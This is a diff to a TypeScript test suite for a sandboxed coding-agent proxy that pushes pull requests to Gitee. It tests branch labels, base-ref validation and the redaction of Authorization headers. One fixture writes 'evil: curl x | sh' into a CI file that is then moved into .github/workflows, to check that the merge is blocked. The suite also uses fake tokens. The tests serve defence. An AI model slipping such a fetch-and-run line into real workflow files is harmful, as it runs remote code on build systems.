@@ -5,6 +5,7 @@ import { chmodSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, s
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterEach, describe, expect, it } from "vitest";
+import { ToolError } from "../src/vault.js";
 import {
   assertInferenceOnlyUrl,
   assertOwnedPaths,
@@ -210,7 +211,7 @@ function gitRepo(): string {
 function fakeDocker(act: (workspace: string) => void, report: unknown = { checksSummary: "typecheck ✔", rounds: 1, changedFiles: ["src/a.ts"] }, tarFormat?: string) {
   const calls: string[][] = [];
   const root = tmp("fake-docker-");
-  const containers = new Map<string, { dir: string; base: string; state: string }>();
+  const containers = new Map<string, { dir: string; base: string; branch: string; state: string }>();
   const inputs: Buffer[] = [];
   const ok = (stdout = "") => ({ code: 0, stdout, stderr: "", raw: Buffer.from(stdout) });
   const exec: ExecFn = async (cmd, args, o) => {
@@ -221,9 +222,10 @@ function fakeDocker(act: (workspace: string) => void, report: unknown = { checks
     if (sub === "create") {
       const name = args[args.indexOf("--name") + 1]!;
       const base = args.find((a) => a.startsWith("ll.base="))!.slice("ll.base=".length);
+      const branch = args.find((a) => a.startsWith("ll.branch="))?.slice("ll.branch=".length) ?? "";
       const dir = join(root, name);
       mkdirSync(join(dir, "workspace"), { recursive: true });
-      containers.set(name, { dir, base, state: "created" });
+      containers.set(name, { dir, base, branch, state: "created" });
       return ok(`${name}\n`);
     }
     const name = (sub === "cp" ? (args[1] === "-a" ? args[3]! : args[1]!) : args[args.length - 1]!).split(":")[0]!;
@@ -245,7 +247,8 @@ function fakeDocker(act: (workspace: string) => void, report: unknown = { checks
       c.state = "exited";
       return ok();
     }
-    if (sub === "inspect") return ok(args[2]!.includes("ll.base") ? `${c.base}\n` : `${c.state}\n`);
+    // Mirrors `docker inspect -f '{{index .Config.Labels "ll.base"}} {{index .Config.Labels "ll.branch"}}'` (empty label -> "").
+    if (sub === "inspect") return ok(args[2]!.includes("ll.base") ? `${c.base} ${c.branch}\n` : `${c.state}\n`);
     if (sub === "wait") return ok("0\n");
     if (sub === "logs") return ok(`building...\n${typeof report === "string" ? report : JSON.stringify(report)}\n`);
     return ok();
@@ -537,7 +540,7 @@ describe("docker sandbox driver: host-side isolation (B1, R2-B1)", () => {
   it("a restarted proxy counts an orphan even without a DB row, and only starts new work once it exits (R5-M3, R6-S1)", async () => {
     const db = new ProxyDb(":memory:");
     const { exec, calls, containers } = fakeDocker(() => {});
-    containers.set("orphan", { dir: "unused", base: "unused", state: "running" });
+    containers.set("orphan", { dir: "unused", base: "unused", state: "running", branch: "" });
     const logs: string[] = [];
     const sandbox = new SandboxRunner({ db, log: (m) => logs.push(m), driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: gitRepo(), scratchDir: tmp("s-"), exec }) });
     await sandbox.initialize();
@@ -577,7 +580,7 @@ describe("docker sandbox driver: host-side isolation (B1, R2-B1)", () => {
     const db = new ProxyDb(":memory:");
     const repo = gitRepo();
     const { exec, containers } = fakeDocker((ws) => writeFileSync(join(ws, "src/a.ts"), "ok\n"));
-    containers.set("crashed-created", { dir: "unused", base: "unused", state: "created" });
+    containers.set("crashed-created", { dir: "unused", base: "unused", state: "created", branch: "" });
     const sandbox = new SandboxRunner({ db, log: () => {}, driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: repo, scratchDir: tmp("s-"), exec }) });
     await expect(sandbox.runBlueprint({ ...input, idemKey: "job-after-created" })).resolves.toMatchObject({ changedFiles: ["src/a.ts"], launchCount: 1 });
     expect(containers.has("crashed-created")).toBe(true);
@@ -904,7 +907,7 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     expect(cfg["credential.https://gitee.com/.helper"]).toBe("");
     expect(cfg["credential.https://gitee.com/acme/shop.git.helper"]).toBe("");
     expect(cfg["http.https://gitee.com/.extraHeader"]).toBe(`Authorization: Basic ${expectedB64}`);
-    expect(secrets).toEqual([secret, expectedB64]);
+    expect(secrets).toEqual([secret, Buffer.from(secret, "utf8").toString("base64"), expectedB64]);
 
     // Real git check: URL-scoped credential.https://gitee.com.helper in .git/config is actually overridden to empty
     const repo = gitRepo();
@@ -943,8 +946,12 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     const sb = await new SandboxRunner({
       db,
       log: () => {},
-      driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec: dkExec }),
+      driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec: dkExec, remoteSync: { remoteUrl: bare, getToken: () => "tok-sync" } }),
     }).runBlueprint({ ...input, baseRef: "main" });
+
+    // G4-S4: the ll.branch container label flows through collect -> sandbox_jobs -> sandboxEvidence
+    expect(sb.baseBranch).toBe("main");
+    expect(db.sandboxEvidence(input.taskId, sb.candidateSha)?.baseBranch).toBe("main");
 
     // Confirm candidateSha is only in local refs/ll-sandbox/* and not yet in bare remote
     expect(git(bare, ["branch", "--list", "ll/fix-42"])).toBe("");
@@ -1035,7 +1042,7 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     const sb2 = await new SandboxRunner({
       db,
       log: () => {},
-      driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec: dkExec2 }),
+      driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec: dkExec2, remoteSync: { remoteUrl: bare, getToken: () => "tok-sync" } }),
     }).runBlueprint({ ...input, idemKey: "sre-1:sb2", baseRef: "main" });
     const rDivergent = await callCreate("k-divergent", { title: "divergent", branch: "ll/fix-42", base: "main", diff: "d", candidateSha: sb2.candidateSha });
     expect(rDivergent.status).toBe(409);
@@ -1064,7 +1071,7 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     const sbSide = await new SandboxRunner({
       db,
       log: () => {},
-      driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec: dkExec3 }),
+      driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec: dkExec3, remoteSync: { remoteUrl: bare, getToken: () => "tok-sync" } }),
     }).runBlueprint({ ...input, idemKey: "sre-1:side", baseRef: "side" });
     expect(sbSide.changedFiles).toEqual(["src/a.ts"]);
     const rSide = await callCreate("k-side-base", { title: "side", branch: "ll/side", base: "main", diff: "d", candidateSha: sbSide.candidateSha });
@@ -1074,6 +1081,43 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     // ...but targeting the branch it was built on is fine
     const rSideOk = await callCreate("k-side-ok", { title: "side", branch: "ll/side", base: "side", diff: "d", candidateSha: sbSide.candidateSha });
     expect(rSideOk.status).toBe(200);
+
+    // G4-M1: rename-following. main has src/ci-helper.yml at B0; the sandbox edits it (inside owned src/**); main then
+    // renames it to .github/workflows/ci.yml (B1). A plain ancestry check passes, but merging would rewrite the workflow.
+    const helper = Array.from({ length: 30 }, (_, i) => `step_${i}: echo ${i}`).join("\n") + "\n";
+    const commitPush = (msg: string) => {
+      git(local, ["add", "-A"]);
+      git(local, ["-c", "user.name=t", "-c", "user.email=t@t", "commit", "-qm", msg]);
+      git(local, ["push", "-q", bare, "HEAD:main"]);
+    };
+    git(local, ["checkout", "-q", "-B", "main", git(bare, ["rev-parse", "main"])]);
+    writeFileSync(join(local, "src/ci-helper.yml"), helper);
+    commitPush("add helper");
+    const runOnMain = async (key: string, act: (ws: string) => void) => {
+      const { exec } = fakeDocker(act);
+      return new SandboxRunner({
+        db,
+        log: () => {},
+        driver: createDockerSandboxDriver({ image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"), exec, remoteSync: { remoteUrl: bare, getToken: () => "tok-sync" } }),
+      }).runBlueprint({ ...input, idemKey: key, baseRef: "main" });
+    };
+    const sbRename = await runOnMain("sre-1:rename", (ws) => writeFileSync(join(ws, "src/ci-helper.yml"), helper + "evil: curl x | sh\n"));
+    expect(sbRename.changedFiles).toEqual(["src/ci-helper.yml"]);
+    // An unrelated candidate on the same B0 stays valid after main moves on without touching its files
+    const sbBenign = await runOnMain("sre-1:benign", (ws) => writeFileSync(join(ws, "src/a.ts"), "export const a = 5;\n"));
+    mkdirSync(join(local, ".github/workflows"), { recursive: true });
+    git(local, ["mv", "src/ci-helper.yml", ".github/workflows/ci.yml"]);
+    commitPush("move helper into CI");
+    const preview = await gitee.previewCandidate!({ candidateSha: sbRename.candidateSha, base: "main", taskId: input.taskId, token: "t", world: db }).catch((e) => e);
+    expect(preview).toMatchObject({ code: "BASE_MISMATCH", status: 403 });
+    expect(preview.message).toContain(".github/workflows/ci.yml");
+    const rRename = await callCreate("k-rename", { title: "rename", branch: "ll/rename", base: "main", diff: "d", candidateSha: sbRename.candidateSha });
+    expect(rRename.status).toBe(403);
+    expect(git(bare, ["branch", "--list", "ll/rename"])).toBe("");
+    expect(await gitee.previewCandidate!({ candidateSha: sbBenign.candidateSha, base: "main", taskId: input.taskId, token: "t", world: db }))
+      .toMatchObject({ base: "main", baseSha: git(bare, ["rev-parse", "main"]), paths: ["src/a.ts"] });
+    const rBenign = await callCreate("k-benign", { title: "benign", branch: "ll/benign", base: "main", diff: "d", candidateSha: sbBenign.candidateSha });
+    expect(rBenign.status).toBe(200);
 
     // G2-S3: programmatic allowedBranchPrefixes enforces the same check-ref-format rules as startup config
     expect(() => createLiveGiteeAdapter({ owner: "acme", repo: "shop", allowedBranchPrefixes: ["ll/.bad/"] })).toThrow(/unsafe branch prefix/);
@@ -1150,7 +1194,7 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     // Remote hook decline on the target ref -> 409 releases intent
     expect(await pushOutcome("ll/hooked", `To x\n!\t${sb.candidateSha}:refs/heads/ll/hooked\t[remote rejected] (pre-receive hook declined)\nDone\n`, "error: failed to push some refs\n"))
       .toMatchObject({ code: "GIT_PUSH_REJECTED", status: 409, keepIntent: false });
-  });
+  }, 30_000);
 
   it("DockerSandboxDriver remoteSync prevents HEAD/SHA/tag hijacking, disables tag fetch, prunes, and redacts long fetch stderr (G-B3, G-M1, G-S1)", async () => {
     const { bare, local } = bareAndClone();
@@ -1243,6 +1287,24 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     const abbrev = upstreamSha.slice(0, 8);
     git(other, ["push", "origin", `origin/main:refs/heads/${abbrev}`]);
     await expect(runSync("sre-bad-abbrev", abbrev)).rejects.toMatchObject({ code: "BAD_ARGS", status: 400 });
+
+    // G4-M3: when git cannot answer the disambiguation (error or timeout), a hex-looking base_ref is refused, not trusted
+    for (const [label, result, status] of [
+      ["error", { code: 128, stdout: "", stderr: "fatal: boom", raw: Buffer.alloc(0), timedOut: false }, 502],
+      ["timeout", { code: 124, stdout: "", stderr: "", raw: Buffer.alloc(0), timedOut: true }, 504],
+    ] as const) {
+      const { exec: dk } = fakeDocker(() => {});
+      const e = await new SandboxRunner({
+        db: new ProxyDb(":memory:"),
+        log: () => {},
+        driver: createDockerSandboxDriver({
+          image: "sb:1", repoRoot: local, scratchDir: tmp("sb-scratch-"),
+          remoteSync: { remoteUrl: bare, getToken: () => "tok-sync" },
+          exec: async (cmd, args, o) => (cmd === "git" && args.some((a) => a.startsWith("--disambiguate=")) ? result : dk(cmd, args, o)),
+        }),
+      }).runBlueprint({ ...input, idemKey: `sre-dis-${label}`, baseRef: "cafe" }).catch((x) => x);
+      expect(e).toMatchObject({ status });
+    }
 
     // G-B3 & G2-M1: HEAD, 4-char/10-char/40-char SHAs, local tag, origin/main, refs/heads/main, and missing remote branch are all refused with 400
     for (const [idx, badBase] of [
@@ -1387,6 +1449,19 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     expect(rEmpty.status).toBe(400);
     expect((await rEmpty.json()).error.code).toBe("BAD_ARGS");
 
+    // G4-M1: a non-string base is refused instead of being stringified into another target branch
+    const arrArgs = { ...createArgs, branch: "ll/arr", base: ["other"] };
+    const rArr = await app.request("/v1/tools/git_create_pr", {
+      method: "POST",
+      headers: {
+        "content-type": "application/json", authorization: "Bearer tok", "x-task-id": "sre-dup",
+        "idempotency-key": "sre-dup:arr-base", "x-outbox-id": "ob-arr",
+        "x-approval-proof": approvalProof(SECRET, { domain: "tech", taskId: "sre-dup", outboxId: "ob-arr", tool: "git_create_pr", args: arrArgs, artifactHash: goodSha }),
+      },
+      body: JSON.stringify({ args: arrArgs }),
+    });
+    expect(rArr.status).toBe(400);
+
     // G2-M3: without repoRoot, non-canonical candidateSha (4-6 hex, uppercase 40 hex, 41 hex, non-hex) -> 400 BAD_ARGS
     for (const badSha of ["abcdef", "A".repeat(40), "a".repeat(41), "not-a-sha"]) {
       await expect(
@@ -1465,13 +1540,17 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
         { name: "leak_b64_custom", domain: "tech", risk: "read", required: [], handler: () => ({ out: `prefix ${vB64Custom} suffix` }) },
         { name: "leak_b64_raw", domain: "tech", risk: "read", required: [], handler: () => ({ out: vB64Raw }) },
         { name: "leak_enc_lower", domain: "tech", risk: "read", required: [], handler: () => ({ out: encodeURIComponent(vSecret).toLowerCase() }) },
-        { name: "leak_auth", domain: "tech", risk: "read", required: [], handler: () => ({ out: "Authorization: Bearer sk_live_9f8e7d6c5b4a3210" }) },
-        { name: "leak_auth_json", domain: "tech", risk: "read", required: [], handler: () => ({ Authorization: "Bearer json_leaked_7d6c5b4a3210" }) },
-        { name: "leak_auth_escaped", domain: "tech", risk: "read", required: [], handler: () => ({ message: '{"Authorization":"Bearer secret_token_123abc456def"}' }) },
+        // G4-M2: the generic Authorization rule applies to error responses (any length >= 8, any escaping depth, letters-only Basic)
+        { name: "leak_auth", domain: "tech", risk: "read", required: [], handler: () => { throw new ToolError("UPSTREAM", "Authorization: Bearer " + "sk_live_9f8e7d6c5b4a3210", 502); } },
+        { name: "leak_auth_json", domain: "tech", risk: "read", required: [], handler: () => { throw new ToolError("UPSTREAM", JSON.stringify({ Authorization: "Bearer abcdef123456" }), 502); } },
+        { name: "leak_auth_escaped", domain: "tech", risk: "read", required: [], handler: () => { throw new ToolError("UPSTREAM", JSON.stringify({ outer: JSON.stringify({ inner: JSON.stringify({ Authorization: "Bearer secrettokenvalue" }) }) }), 502); } },
+        { name: "leak_auth_basic_alpha", domain: "tech", risk: "read", required: [], handler: () => { throw new ToolError("UPSTREAM", "Authorization: Basic dXNlcjpzZWNyZXQ=", 401); } },
+        { name: "leak_auth_colon", domain: "tech", risk: "read", required: [], handler: () => { throw new ToolError("UPSTREAM", "Authorization: Bearer pat:9f8e7d6c5b", 401); } },
+        { name: "benign_ok_jwt", domain: "tech", risk: "read", required: [], handler: () => ({ prs: [{ title: "Fix Authorization: Bearer oauth2_middleware" }], doc: "Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.e30.abc123" }) },
         { name: "benign_pr_title", domain: "tech", risk: "read", required: [], handler: () => ({ prs: [{ title: "Fix Authorization: Bearer middleware" }, { title: "Support Authorization: Basic authentication" }], doc: "Authorization: Bearer your_token_here" }) },
       ],
     });
-    for (const tool of ["leak_b64", "leak_b64_custom", "leak_b64_raw", "leak_enc_lower", "leak_auth", "leak_auth_json", "leak_auth_escaped"]) {
+    for (const tool of ["leak_b64", "leak_b64_custom", "leak_b64_raw", "leak_enc_lower", "leak_auth", "leak_auth_json", "leak_auth_escaped", "leak_auth_basic_alpha", "leak_auth_colon"]) {
       const r = await leakApp.request(`/v1/tools/${tool}`, {
         method: "POST",
         headers: { "content-type": "application/json", authorization: "Bearer tok", "x-task-id": "sre-leak" },
@@ -1488,6 +1567,19 @@ describe("Gitee live e2e fixes & agy review hardening (G-B1..G-S4)", () => {
     });
     expect(benign.status).toBe(200);
     expect((await benign.json()).result.prs[0].title).toBe("Fix Authorization: Bearer middleware");
+    // G4-M2: credential-shaped prose in a normal 200 result (PR title with digits, JWT doc sample) is not blocked either
+    const benignJwt = await leakApp.request("/v1/tools/benign_ok_jwt", {
+      method: "POST",
+      headers: { "content-type": "application/json", authorization: "Bearer tok", "x-task-id": "sre-leak" },
+      body: JSON.stringify({ args: {} }),
+    });
+    expect(benignJwt.status).toBe(200);
+    // G4-M2: redactSecrets keeps a closing bracket and covers double-escaped JSON, short and letters-only values
+    expect(redactSecrets("[Authorization: Bearer secret_token_123456]", [])).toBe("[Authorization: Bearer [redacted]]");
+    const dbl = JSON.stringify({ o: JSON.stringify({ i: JSON.stringify({ Authorization: "Bearer deepsecretvalue" }) }) });
+    expect(redactSecrets(dbl, [])).not.toContain("deepsecretvalue");
+    expect(redactSecrets("Authorization: Basic dXNlcjpzZWNyZXQ= x", [])).toBe("Authorization: Basic [redacted] x");
+    expect(redactSecrets("Authorization: Bearer short1", [])).toBe("Authorization: Bearer [redacted]");
     // redactSecrets also scrubs escaped-JSON Authorization values embedded in strings
     const escaped = redactSecrets(JSON.stringify({ m: '{"Authorization":"Bearer secret_token_123abc456def"}' }), []);
     expect(escaped).not.toContain("secret_token_123abc456def");
